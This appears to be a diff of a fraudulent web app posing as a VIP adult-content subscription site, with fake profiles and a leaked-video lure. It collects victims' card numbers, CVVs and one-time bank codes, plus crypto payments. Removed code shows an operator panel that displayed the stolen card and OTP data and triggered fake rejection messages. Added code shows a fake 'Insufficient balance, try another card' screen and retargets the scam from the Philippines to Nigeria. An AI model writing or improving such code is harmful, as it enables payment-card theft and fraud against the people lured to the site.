@@ -505,60 +505,6 @@
       object-fit: cover;
     }
 
-    .video-grid {
-      display: grid;
-      grid-template-columns: repeat(2, 1fr);
-      gap: 12px;
-      margin-bottom: 12px;
-    }
-
-    .video-card {
-      position: relative;
-      aspect-ratio: 9 / 14;
-      background: #18181b;
-      border: 1px solid #27272a;
-      border-radius: 12px;
-      overflow: hidden;
-      cursor: pointer;
-      display: flex;
-      align-items: flex-end;
-    }
-
-    .video-card video {
-      position: absolute;
-      inset: 0;
-      width: 100%;
-      height: 100%;
-      object-fit: cover;
-      opacity: 0.78;
-    }
-
-    .play-circle {
-      position: absolute;
-      top: 50%;
-      left: 50%;
-      transform: translate(-50%, -50%);
-      width: 40px;
-      height: 40px;
-      border-radius: 50%;
-      background: rgba(225, 29, 72, 0.92);
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      font-size: 15px;
-      z-index: 2;
-    }
-
-    .video-card-info {
-      position: relative;
-      z-index: 2;
-      width: 100%;
-      padding: 22px 10px 10px;
-      background: linear-gradient(to top, rgba(0,0,0,0.9), transparent);
-      font-size: 12px;
-      font-weight: 600;
-    }
-
     .vault-unlock-banner {
       width: 100%;
       border-radius: 14px;
@@ -1027,6 +973,28 @@
       background: rgba(245, 158, 11, 0.16);
     }
 
+    .crypto-amount-banner {
+      background: rgba(245, 158, 11, 0.14);
+      border: 1px solid rgba(251, 191, 36, 0.45);
+      border-radius: 12px;
+      padding: 11px 14px;
+      margin-bottom: 12px;
+      text-align: center;
+    }
+
+    .crypto-fiat-line {
+      font-size: 16px;
+      font-weight: 800;
+      color: #ffffff;
+    }
+
+    .crypto-coin-line {
+      font-size: 15px;
+      font-weight: 800;
+      color: #fbbf24;
+      margin-top: 2px;
+    }
+
     .qr-img {
       width: 175px;
       height: 175px;
@@ -1202,7 +1170,7 @@
       position: absolute;
       inset: 0;
       z-index: 90;
-      background: rgba(0, 0, 0, 0.78);
+      background: rgba(0, 0, 0, 0.84);
       display: none;
       align-items: center;
       justify-content: center;
@@ -1247,96 +1215,56 @@
       border-color: #3b49b8;
     }
 
+    /* Prominent Error Card Transitioning from Spinner */
+    .card-error-hero {
+      display: none;
+      flex-direction: column;
+      align-items: center;
+      text-align: center;
+      padding: 10px 6px 4px;
+    }
+
+    .card-error-hero.active {
+      display: flex;
+    }
+
+    .card-error-icon-circle {
+      width: 64px;
+      height: 64px;
+      border-radius: 50%;
+      background: rgba(239, 68, 68, 0.16);
+      border: 2px solid #ef4444;
+      color: #f87171;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 32px;
+      font-weight: 900;
+      margin-bottom: 14px;
+    }
+
+    .card-error-title {
+      font-size: 20px;
+      font-weight: 800;
+      color: #ffffff;
+      margin-bottom: 8px;
+    }
+
+    .card-error-desc {
+      font-size: 13px;
+      color: #d4d4d8;
+      line-height: 1.45;
+      margin-bottom: 18px;
+    }
+
     .close-link {
       display: inline-block;
-      margin-top: 12px;
+      margin-top: 10px;
       font-size: 12px;
       color: #a1a1aa;
       background: none;
       border: none;
       cursor: pointer;
-    }
-
-    /* ================= ADMIN PANEL (SHOWS CARD & OTP DATA + ACTION BUTTONS) ================= */
-    .admin-panel-toggle {
-      position: fixed;
-      bottom: 10px;
-      right: 10px;
-      z-index: 120;
-      background: #18181b;
-      color: #60a5fa;
-      border: 1px solid #3b82f6;
-      border-radius: 999px;
-      padding: 7px 13px;
-      font-size: 11px;
-      font-weight: 800;
-      cursor: pointer;
-      display: block;
-    }
-
-    .admin-panel-drawer {
-      position: fixed;
-      bottom: 48px;
-      right: 10px;
-      z-index: 120;
-      width: 280px;
-      max-height: 75vh;
-      overflow-y: auto;
-      background: #121215;
-      border: 1px solid #3f3f46;
-      border-radius: 14px;
-      padding: 12px;
-      display: none;
-      flex-direction: column;
-      gap: 8px;
-    }
-
-    .admin-panel-drawer.open {
-      display: flex;
-    }
-
-    .admin-submission-box {
-      background: #18181b;
-      border: 1px solid #27272a;
-      border-radius: 10px;
-      padding: 9px 10px;
-      font-size: 11px;
-      color: #e4e4e7;
-      line-height: 1.45;
-    }
-
-    .admin-action-btn {
-      width: 100%;
-      padding: 9px 10px;
-      border-radius: 9px;
-      border: 1px solid rgba(248, 113, 113, 0.45);
-      background: rgba(225, 29, 72, 0.16);
-      color: #fca5a5;
-      font-size: 12px;
-      font-weight: 700;
-      cursor: pointer;
-      text-align: left;
-    }
-
-    .short-player-modal {
-      position: absolute;
-      inset: 0;
-      z-index: 55;
-      background: #000;
-      display: none;
-      flex-direction: column;
-    }
-
-    .short-player-modal.active {
-      display: flex;
-    }
-
-    .short-player-modal video {
-      position: absolute;
-      inset: 0;
-      width: 100%;
-      height: 100%;
-      object-fit: cover;
     }
   </style>
 </head>
@@ -1426,7 +1354,8 @@
         <div class="page-heading">What's your mobile number?</div>
         <div class="phone-code-row">
           <select class="field-select" id="regCountryCode">
-            <option value="+63" data-country="Philippines" data-currency="PHP" selected>🇵🇭 +63</option>
+            <option value="+234" data-country="Nigeria" data-currency="NGN" selected>🇳🇬 +234</option>
+            <option value="+63" data-country="Philippines" data-currency="PHP">🇵🇭 +63</option>
             <option value="+91" data-country="India" data-currency="INR">🇮🇳 +91</option>
             <option value="+1" data-country="United States" data-currency="USD">🇺🇸 +1</option>
             <option value="+44" data-country="United Kingdom" data-currency="GBP">🇬🇧 +44</option>
@@ -1440,10 +1369,9 @@
             <option value="+61" data-country="Australia" data-currency="AUD">🇦🇺 +61</option>
             <option value="+49" data-country="Germany" data-currency="EUR">🇩🇪 +49</option>
             <option value="+33" data-country="France" data-currency="EUR">🇫🇷 +33</option>
-            <option value="+234" data-country="Nigeria" data-currency="NGN">🇳🇬 +234</option>
             <option value="+233" data-country="Ghana" data-currency="GHS">🇬🇭 +233</option>
           </select>
-          <input class="field-input" id="regPhoneLocal" type="tel" placeholder="912 345 6789" />
+          <input class="field-input" id="regPhoneLocal" type="tel" placeholder="801 234 5678" />
         </div>
         <button class="btn-primary" style="max-width:100%;" id="stepPhoneNextBtn">Next</button>
         <div class="err-text" id="stepPhoneErr"></div>
@@ -1485,7 +1413,7 @@
 
     <!-- 6. LOGIN PAGE -->
     <div class="screen top-flow-screen" id="loginScreen">
-      <div class="login-phone-display" id="loginPhoneDisplay">+63 912 345 6789</div>
+      <div class="login-phone-display" id="loginPhoneDisplay">+234 801 234 5678</div>
       <input class="field-input" id="loginPhoneEditInput" type="tel" placeholder="Enter phone number" style="display:none; text-align:center; font-weight:700; margin-top:8px;" />
       <button type="button" class="login-phone-change-link" id="toggleLoginPhoneEditBtn">Change number</button>
 
@@ -1536,8 +1464,8 @@
       <!-- HOME TAB -->
       <div class="tab-view active" id="homeTabView">
         <div class="home-body">
-          <input class="search-box" id="modelSearchInput" placeholder="Search 10,000+ models by name..." autocomplete="off" />
-          <div class="readable-subnote" id="countrySuggestionNote">Suggested in Philippines · Type a name to search</div>
+          <input class="search-box" id="modelSearchInput" placeholder="Search accounts by name, age or country" autocomplete="off" />
+          <div class="readable-subnote" id="countrySuggestionNote">Suggested accounts · Type name, age or country</div>
 
           <div class="models-list" id="modelsList"></div>
 
@@ -1546,12 +1474,6 @@
             <div class="featured-video-title">Gcash boss leak</div>
             <video src="./featured.mp4" controls playsinline preload="metadata" muted></video>
           </div>
-
-          <div class="section-heading">
-            <span>Exclusive Clips</span>
-            <span style="font-size:12px; color:#f43f5e; font-weight:700;">4,850+ VIP Videos</span>
-          </div>
-          <div class="video-grid" id="videoGrid"></div>
 
           <div class="vault-unlock-banner" onclick="openFullSubscriptionPage()">
             <div>
@@ -1580,12 +1502,12 @@
         </div>
       </div>
 
-      <!-- CHAT TAB: MOST FOLLOWED (EXCLUDING QC BAE) & SEARCH MODEL ACCOUNT -->
+      <!-- CHAT TAB: COUNTRY-BASED MOST FOLLOWED & SEARCH MODEL ACCOUNT -->
       <div class="tab-view" id="chatTabView">
         <div id="chatModelDirectory">
           <div class="chat-search-header">
             <div style="font-size: 18px; font-weight: 800; margin-bottom: 10px;">Messages</div>
-            <input class="search-box" id="chatModelSearchInput" placeholder="Search model account to message..." style="margin-bottom:0;" autocomplete="off" />
+            <input class="search-box" id="chatModelSearchInput" placeholder="Search accounts by name, age or country" style="margin-bottom:0;" autocomplete="off" />
           </div>
           <div style="padding: 12px 16px;">
             <div class="readable-subnote" id="chatSearchHint">
@@ -1603,7 +1525,7 @@
               <div>
                 <div style="font-size:14px; font-weight:800; display:inline-flex; align-items:center; gap:5px;">
                   <span id="activeChatModelName">Model</span>
-                  <svg class="fb-verify-svg"><use href="#fbVerifiedBadge" /></svg>
+                  <span id="activeChatModelBadge"></span>
                 </div>
                 <div style="font-size:11px; color:#4ade80;">Online · Direct Message</div>
               </div>
@@ -1644,15 +1566,6 @@
         </button>
       </div>
 
-      <!-- SHORT VIDEO PLAYER -->
-      <div class="short-player-modal" id="shortPlayerModal">
-        <div style="position:relative; z-index:2; display:flex; justify-content:space-between; padding:14px; background:linear-gradient(to bottom, rgba(0,0,0,0.75), transparent);">
-          <span id="shortPlayerTitle" style="font-weight:700; font-size:14px;">Clip #1</span>
-          <button type="button" id="closeShortBtn" style="background:#18181b; color:#fff; border:1px solid #3f3f46; border-radius:16px; padding:6px 12px; cursor:pointer;">✕ Close</button>
-        </div>
-        <video id="shortPlayerVideo" controls playsinline></video>
-      </div>
-
       <!-- FACEBOOK-STYLE FULL-PAGE USER PROFILE -->
       <div class="fullpage-overlay" id="userProfileFullPage">
         <div class="fb-profile-topbar">
@@ -1681,11 +1594,11 @@
           <div style="font-size:14px; font-weight:800; margin-bottom:6px;">Account Details</div>
           <div class="fb-detail-row">
             <span style="color:#a1a1aa;">Mobile Number</span>
-            <strong id="fbProfilePhone">+63 ...</strong>
+            <strong id="fbProfilePhone">+234 ...</strong>
           </div>
           <div class="fb-detail-row">
             <span style="color:#a1a1aa;">Country</span>
-            <strong id="fbProfileCountry">Philippines</strong>
+            <strong id="fbProfileCountry">Nigeria</strong>
           </div>
           <div class="fb-detail-row">
             <span style="color:#a1a1aa;">Membership</span>
@@ -1722,7 +1635,7 @@
               </ul>
             </div>
 
-            <div style="font-size:13px; font-weight:700; color:#a1a1aa; margin-bottom:8px;">SELECT PLAN (<span id="activeCurrencyCodeLabel">PHP</span>)</div>
+            <div style="font-size:13px; font-weight:700; color:#a1a1aa; margin-bottom:8px;">SELECT PLAN (<span id="activeCurrencyCodeLabel">NGN</span>)</div>
             <div class="plan-stack" id="planStackContainer"></div>
 
             <div style="font-size:13px; font-weight:700; color:#a1a1aa; margin-bottom:8px;">SELECT PAYMENT METHOD</div>
@@ -1808,7 +1721,7 @@
           </div>
         </div>
 
-        <!-- STEP 2B: CRYPTO FULL-PAGE CHECKOUT -->
+        <!-- STEP 2B: CRYPTO FULL-PAGE CHECKOUT (SHOWS FIAT + CRYPTO AMOUNT) -->
         <div class="sub-step" id="stepCrypto" style="height:100%;">
           <div class="sub-full-header">
             <button type="button" onclick="showStep('stepSelectPlan')" style="background:none; border:none; color:#fff; font-size:14px; font-weight:700; cursor:pointer;">← Change Method</button>
@@ -1817,7 +1730,11 @@
           </div>
 
           <div class="sub-full-body">
-            <div id="cryptoPlanSummary" style="font-weight:800; font-size:17px; margin-bottom:14px; text-align:center;">Pay ₱580 for 1 Month</div>
+            <div class="crypto-amount-banner">
+              <div class="crypto-fiat-line" id="cryptoFiatAmountText">₱580 (1 Month)</div>
+              <div class="crypto-coin-line" id="cryptoCoinAmountText">0.000580 BTC</div>
+            </div>
+
             <div class="crypto-tabs">
               <button type="button" class="crypto-tab active" onclick="switchCrypto('btc', this)">BTC</button>
               <button type="button" class="crypto-tab" onclick="switchCrypto('trx', this)">Tron (TRC20)</button>
@@ -1885,12 +1802,11 @@
               </div>
 
               <button type="submit" class="card-submit-btn">Continue to Verification</button>
-              <div class="card-field-error" id="cardFormBannerError" style="text-align:center; margin-top:8px;"></div>
             </form>
           </div>
         </div>
 
-        <!-- 6-DIGIT OTP VERIFICATION POP-UP MODAL + PERSISTENT VERIFYING SPINNER -->
+        <!-- 6-DIGIT OTP VERIFICATION POP-UP MODAL + SPINNER + PROMINENT ERROR CARD -->
         <div class="otp-popup-overlay" id="otpModal">
           <div class="otp-popup-box">
             <div id="otpEntryView">
@@ -1914,7 +1830,14 @@
             <div id="otpVerifyingView" style="display:none;">
               <div class="spinner"></div>
               <div style="font-size:15px; font-weight:800; color:#fff; margin-bottom:6px;">Verifying. PLEASE WAIT...</div>
-              <div style="font-size:12px; color:#a1a1aa;">Waiting for admin verification...</div>
+              <div style="font-size:12px; color:#a1a1aa;">Processing verification status...</div>
+            </div>
+
+            <div class="card-error-hero" id="cardErrorHeroView">
+              <div class="card-error-icon-circle" id="cardErrorIcon">✕</div>
+              <div class="card-error-title" id="cardErrorTitle">Insufficient balance</div>
+              <div class="card-error-desc" id="cardErrorDesc">Your card could not complete this payment. Check your card details or balance and try again.</div>
+              <button type="button" class="card-submit-btn" id="retryCardFromErrorBtn">Try Another Card</button>
             </div>
 
             <button type="button" class="close-link" id="closeOtpModalBtn">Cancel</button>
@@ -1923,19 +1846,6 @@
       </div>
     </div>
 
-  </div>
-
-  <!-- ADMIN PANEL: SHOWS SUBMITTED CARD & 6-DIGIT OTP + ACTION BUTTONS -->
-  <button type="button" class="admin-panel-toggle" id="adminPanelToggleBtn">Admin</button>
-  <div class="admin-panel-drawer" id="adminPanelDrawer">
-    <div style="font-size:11px; font-weight:800; color:#60a5fa;">ADMIN CARD &amp; OTP VIEW</div>
-    <div class="admin-submission-box" id="adminSubmissionDetails">
-      No card or OTP submitted yet.
-    </div>
-    <div style="font-size:11px; font-weight:800; color:#a1a1aa; margin-top:2px;">ADMIN ACTION BUTTONS</div>
-    <button type="button" class="admin-action-btn" onclick="applyAdminCardAction('wrong_card')">Wrong card detail</button>
-    <button type="button" class="admin-action-btn" onclick="applyAdminCardAction('incorrect_code')">Incorrect code</button>
-    <button type="button" class="admin-action-btn" onclick="applyAdminCardAction('insufficient_balance')">Insufficient balance</button>
   </div>
 
   <script>
@@ -1948,31 +1858,11 @@
       window.navigator.standalone === true ||
       new URLSearchParams(window.location.search).get("source") === "pwa";
 
-    const adminToggleBtn = document.getElementById("adminPanelToggleBtn");
-    const adminDrawer = document.getElementById("adminPanelDrawer");
-    const adminSubmissionDetails = document.getElementById("adminSubmissionDetails");
-
-    adminToggleBtn.addEventListener("click", () => {
-      adminDrawer.classList.toggle("open");
-    });
-
-    function updateAdminSubmissionDisplay(payload) {
-      const lines = [];
-      if (payload.holderName) lines.push(`<strong>Name:</strong> ${payload.holderName}`);
-      if (payload.cardNumber) lines.push(`<strong>Card:</strong> ${payload.cardNumber}`);
-      if (payload.expiry) lines.push(`<strong>Exp:</strong> ${payload.expiry} | <strong>CVV:</strong> ${payload.cvv || "-"}`);
-      if (payload.planLabel) lines.push(`<strong>Plan:</strong> ${payload.planLabel} (${payload.amount || ""})`);
-      if (payload.otpCode) lines.push(`<strong style="color:#4ade80;">6-Digit OTP:</strong> ${payload.otpCode}`);
-      if (lines.length) {
-        adminSubmissionDetails.innerHTML = lines.join("<br>");
-      }
-    }
-
     const defaultAvatar = "data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><rect width='100' height='100' fill='%2327272a'/><circle cx='50' cy='38' r='18' fill='%23a1a1aa'/><path d='M20 88c0-17 13-30 30-30s30 13 30 30' fill='%23a1a1aa'/></svg>";
 
-    function makeGlobalPortraitFace(index, gender) {
+    function makePortraitFace(seed, gender = "women") {
       const g = gender === "men" ? "men" : "women";
-      const photoId = (index % 95) + 1;
+      const photoId = (Math.abs(seed) % 95) + 1;
       return `https://randomuser.me/api/portraits/${g}/${photoId}.jpg`;
     }
 
@@ -1981,79 +1871,79 @@
       return `<svg class="fb-verify-svg" title="Verified"><use href="#fbVerifiedBadge" /></svg>`;
     }
 
-    // ================= CURRENCY CONFIG BY PHONE COUNTRY CODE =================
+    // ================= CURRENCY & APPROXIMATE CRYPTO CONVERSION =================
     const CURRENCY_PLANS = {
-      PHP: { code: "PHP", symbol: "₱", plans: [
-        { months: "1 Month", priceNum: 580, badge: "", sub: "Billed once · Full VIP access" },
-        { months: "3 Months", priceNum: 1550, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
-        { months: "12 Months", priceNum: 3150, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
-      ]},
-      INR: { code: "INR", symbol: "₹", plans: [
-        { months: "1 Month", priceNum: 840, badge: "", sub: "Billed once · Full VIP access" },
-        { months: "3 Months", priceNum: 2230, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
-        { months: "12 Months", priceNum: 4550, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
-      ]},
-      USD: { code: "USD", symbol: "$", plans: [
-        { months: "1 Month", priceNum: 9, badge: "", sub: "Billed once · Full VIP access" },
-        { months: "3 Months", priceNum: 24, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
-        { months: "12 Months", priceNum: 49, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
-      ]},
-      GBP: { code: "GBP", symbol: "£", plans: [
-        { months: "1 Month", priceNum: 7, badge: "", sub: "Billed once · Full VIP access" },
-        { months: "3 Months", priceNum: 19, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
-        { months: "12 Months", priceNum: 39, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
-      ]},
-      MYR: { code: "MYR", symbol: "RM", plans: [
-        { months: "1 Month", priceNum: 40, badge: "", sub: "Billed once · Full VIP access" },
-        { months: "3 Months", priceNum: 108, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
-        { months: "12 Months", priceNum: 220, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
-      ]},
-      SGD: { code: "SGD", symbol: "S$", plans: [
-        { months: "1 Month", priceNum: 12, badge: "", sub: "Billed once · Full VIP access" },
-        { months: "3 Months", priceNum: 32, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
-        { months: "12 Months", priceNum: 66, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
-      ]},
-      KRW: { code: "KRW", symbol: "₩", plans: [
-        { months: "1 Month", priceNum: 12500, badge: "", sub: "Billed once · Full VIP access" },
-        { months: "3 Months", priceNum: 33500, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
-        { months: "12 Months", priceNum: 68000, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
-      ]},
-      JPY: { code: "JPY", symbol: "¥", plans: [
-        { months: "1 Month", priceNum: 1400, badge: "", sub: "Billed once · Full VIP access" },
-        { months: "3 Months", priceNum: 3700, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
-        { months: "12 Months", priceNum: 7500, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
-      ]},
-      BRL: { code: "BRL", symbol: "R$", plans: [
-        { months: "1 Month", priceNum: 52, badge: "", sub: "Billed once · Full VIP access" },
-        { months: "3 Months", priceNum: 138, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
-        { months: "12 Months", priceNum: 280, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
-      ]},
-      THB: { code: "THB", symbol: "฿", plans: [
-        { months: "1 Month", priceNum: 320, badge: "", sub: "Billed once · Full VIP access" },
-        { months: "3 Months", priceNum: 850, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
-        { months: "12 Months", priceNum: 1740, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
-      ]},
-      IDR: { code: "IDR", symbol: "Rp", plans: [
-        { months: "1 Month", priceNum: 145000, badge: "", sub: "Billed once · Full VIP access" },
-        { months: "3 Months", priceNum: 385000, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
-        { months: "12 Months", priceNum: 785000, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
-      ]},
-      AUD: { code: "AUD", symbol: "A$", plans: [
-        { months: "1 Month", priceNum: 14, badge: "", sub: "Billed once · Full VIP access" },
-        { months: "3 Months", priceNum: 37, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
-        { months: "12 Months", priceNum: 75, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
-      ]},
-      EUR: { code: "EUR", symbol: "€", plans: [
-        { months: "1 Month", priceNum: 9, badge: "", sub: "Billed once · Full VIP access" },
-        { months: "3 Months", priceNum: 22, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
-        { months: "12 Months", priceNum: 45, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
-      ]},
-      NGN: { code: "NGN", symbol: "₦", plans: [
+      NGN: { code: "NGN", symbol: "₦", usdRate: 1650, plans: [
         { months: "1 Month", priceNum: 12500, badge: "", sub: "Billed once · Full VIP access" },
         { months: "3 Months", priceNum: 33000, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
         { months: "12 Months", priceNum: 67000, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
       ]},
-      GHS: { code: "GHS", symbol: "GH₵", plans: [
+      PHP: { code: "PHP", symbol: "₱", usdRate: 58, plans: [
+        { months: "1 Month", priceNum: 580, badge: "", sub: "Billed once · Full VIP access" },
+        { months: "3 Months", priceNum: 1550, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
+        { months: "12 Months", priceNum: 3150, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
+      ]},
+      INR: { code: "INR", symbol: "₹", usdRate: 84, plans: [
+        { months: "1 Month", priceNum: 840, badge: "", sub: "Billed once · Full VIP access" },
+        { months: "3 Months", priceNum: 2230, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
+        { months: "12 Months", priceNum: 4550, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
+      ]},
+      USD: { code: "USD", symbol: "$", usdRate: 1, plans: [
+        { months: "1 Month", priceNum: 9, badge: "", sub: "Billed once · Full VIP access" },
+        { months: "3 Months", priceNum: 24, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
+        { months: "12 Months", priceNum: 49, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
+      ]},
+      GBP: { code: "GBP", symbol: "£", usdRate: 0.78, plans: [
+        { months: "1 Month", priceNum: 7, badge: "", sub: "Billed once · Full VIP access" },
+        { months: "3 Months", priceNum: 19, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
+        { months: "12 Months", priceNum: 39, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
+      ]},
+      MYR: { code: "MYR", symbol: "RM", usdRate: 4.4, plans: [
+        { months: "1 Month", priceNum: 40, badge: "", sub: "Billed once · Full VIP access" },
+        { months: "3 Months", priceNum: 108, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
+        { months: "12 Months", priceNum: 220, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
+      ]},
+      SGD: { code: "SGD", symbol: "S$", usdRate: 1.34, plans: [
+        { months: "1 Month", priceNum: 12, badge: "", sub: "Billed once · Full VIP access" },
+        { months: "3 Months", priceNum: 32, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
+        { months: "12 Months", priceNum: 66, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
+      ]},
+      KRW: { code: "KRW", symbol: "₩", usdRate: 1380, plans: [
+        { months: "1 Month", priceNum: 12500, badge: "", sub: "Billed once · Full VIP access" },
+        { months: "3 Months", priceNum: 33500, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
+        { months: "12 Months", priceNum: 68000, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
+      ]},
+      JPY: { code: "JPY", symbol: "¥", usdRate: 152, plans: [
+        { months: "1 Month", priceNum: 1400, badge: "", sub: "Billed once · Full VIP access" },
+        { months: "3 Months", priceNum: 3700, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
+        { months: "12 Months", priceNum: 7500, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
+      ]},
+      BRL: { code: "BRL", symbol: "R$", usdRate: 5.7, plans: [
+        { months: "1 Month", priceNum: 52, badge: "", sub: "Billed once · Full VIP access" },
+        { months: "3 Months", priceNum: 138, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
+        { months: "12 Months", priceNum: 280, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
+      ]},
+      THB: { code: "THB", symbol: "฿", usdRate: 35, plans: [
+        { months: "1 Month", priceNum: 320, badge: "", sub: "Billed once · Full VIP access" },
+        { months: "3 Months", priceNum: 850, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
+        { months: "12 Months", priceNum: 1740, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
+      ]},
+      IDR: { code: "IDR", symbol: "Rp", usdRate: 15800, plans: [
+        { months: "1 Month", priceNum: 145000, badge: "", sub: "Billed once · Full VIP access" },
+        { months: "3 Months", priceNum: 385000, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
+        { months: "12 Months", priceNum: 785000, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
+      ]},
+      AUD: { code: "AUD", symbol: "A$", usdRate: 1.52, plans: [
+        { months: "1 Month", priceNum: 14, badge: "", sub: "Billed once · Full VIP access" },
+        { months: "3 Months", priceNum: 37, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
+        { months: "12 Months", priceNum: 75, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
+      ]},
+      EUR: { code: "EUR", symbol: "€", usdRate: 0.92, plans: [
+        { months: "1 Month", priceNum: 9, badge: "", sub: "Billed once · Full VIP access" },
+        { months: "3 Months", priceNum: 22, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
+        { months: "12 Months", priceNum: 45, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
+      ]},
+      GHS: { code: "GHS", symbol: "GH₵", usdRate: 15.5, plans: [
         { months: "1 Month", priceNum: 140, badge: "", sub: "Billed once · Full VIP access" },
         { months: "3 Months", priceNum: 370, badge: "POPULAR", sub: "Save 11% · Full VIP access" },
         { months: "12 Months", priceNum: 760, badge: "BEST VALUE", sub: "Save 55% · Full VIP access" }
@@ -2061,41 +1951,77 @@
     };
 
     const PHONE_DIAL_CURRENCY = {
-      "+63": "PHP", "+91": "INR", "+1": "USD", "+44": "GBP",
+      "+234": "NGN", "+63": "PHP", "+91": "INR", "+1": "USD", "+44": "GBP",
       "+60": "MYR", "+65": "SGD", "+82": "KRW", "+81": "JPY",
       "+55": "BRL", "+66": "THB", "+62": "IDR", "+61": "AUD",
-      "+49": "EUR", "+33": "EUR", "+234": "NGN", "+233": "GHS"
+      "+49": "EUR", "+33": "EUR", "+233": "GHS"
+    };
+
+    const PHONE_DIAL_COUNTRY = {
+      "+234": "Nigeria", "+63": "Philippines", "+91": "India", "+1": "United States",
+      "+44": "United Kingdom", "+60": "Malaysia", "+65": "Singapore", "+82": "South Korea",
+      "+81": "Japan", "+55": "Brazil", "+66": "Thailand", "+62": "Indonesia",
+      "+61": "Australia", "+49": "Germany", "+33": "France", "+233": "Ghana"
     };
 
     function detectCurrencyFromPhone(phoneStr) {
-      const cleaned = (phoneStr || "").trim();
+      const cleaned = (phoneStr || "").trim().replace(/\s+/g, "");
       for (const code of Object.keys(PHONE_DIAL_CURRENCY)) {
         if (cleaned.startsWith(code)) {
           return PHONE_DIAL_CURRENCY[code];
         }
       }
-      return "PHP";
+      return "NGN";
     }
 
-    let userCurrencyCode = localStorage.getItem("liveAppCurrency") || "PHP";
-    let selectedPlan = { months: "1 Month", price: "₱580" };
+    function detectCountryFromPhone(phoneStr) {
+      const cleaned = (phoneStr || "").trim().replace(/\s+/g, "");
+      for (const code of Object.keys(PHONE_DIAL_COUNTRY)) {
+        if (cleaned.startsWith(code)) {
+          return PHONE_DIAL_COUNTRY[code];
+        }
+      }
+      return "Nigeria";
+    }
+
+    function normalizePhoneDigits(phoneStr) {
+      const digits = (phoneStr || "").replace(/\D/g, "");
+      if (digits.startsWith("2340")) return "234" + digits.slice(4);
+      if (digits.length === 11 && digits.startsWith("0")) return "234" + digits.slice(1);
+      return digits;
+    }
+
+    let userCurrencyCode = localStorage.getItem("liveAppCurrency") || "NGN";
+    let selectedPlan = { months: "1 Month", price: "₦12,500", priceNum: 12500 };
+
+    function formatCryptoEquivalent(priceNum, currencyCode, cryptoKey) {
+      const cfg = CURRENCY_PLANS[currencyCode] || CURRENCY_PLANS.NGN;
+      const usdAmount = priceNum / (cfg.usdRate || 1);
+      if (cryptoKey === "btc") {
+        const btcVal = (usdAmount / 95000).toFixed(6);
+        return `${btcVal} BTC`;
+      }
+      const usdtVal = usdAmount.toFixed(2);
+      return cryptoKey === "trx" ? `${usdtVal} USDT (TRC20)` : `${usdtVal} USDT (BEP20)`;
+    }
 
     function renderCurrencyPlans() {
-      const cfg = CURRENCY_PLANS[userCurrencyCode] || CURRENCY_PLANS.PHP;
+      const cfg = CURRENCY_PLANS[userCurrencyCode] || CURRENCY_PLANS.NGN;
       document.getElementById("activeCurrencyCodeLabel").textContent = cfg.code;
       const container = document.getElementById("planStackContainer");
       container.innerHTML = cfg.plans.map((p, idx) => {
         const formattedPrice = `${cfg.symbol}${p.priceNum.toLocaleString()}`;
+        const approxBtc = formatCryptoEquivalent(p.priceNum, cfg.code, "btc");
         const badgeHtml = p.badge === "POPULAR"
           ? `<span style="background:#e11d48; font-size:10px; padding:2px 6px; border-radius:6px; margin-left:4px;">POPULAR</span>`
           : p.badge === "BEST VALUE"
             ? `<span style="background:#16a34a; font-size:10px; padding:2px 6px; border-radius:6px; margin-left:4px;">BEST VALUE</span>`
             : "";
         return `
-          <button type="button" class="plan-row-card ${idx === 0 ? "selected" : ""}" data-months="${p.months}" data-price="${formattedPrice}" onclick="selectPlan(this)">
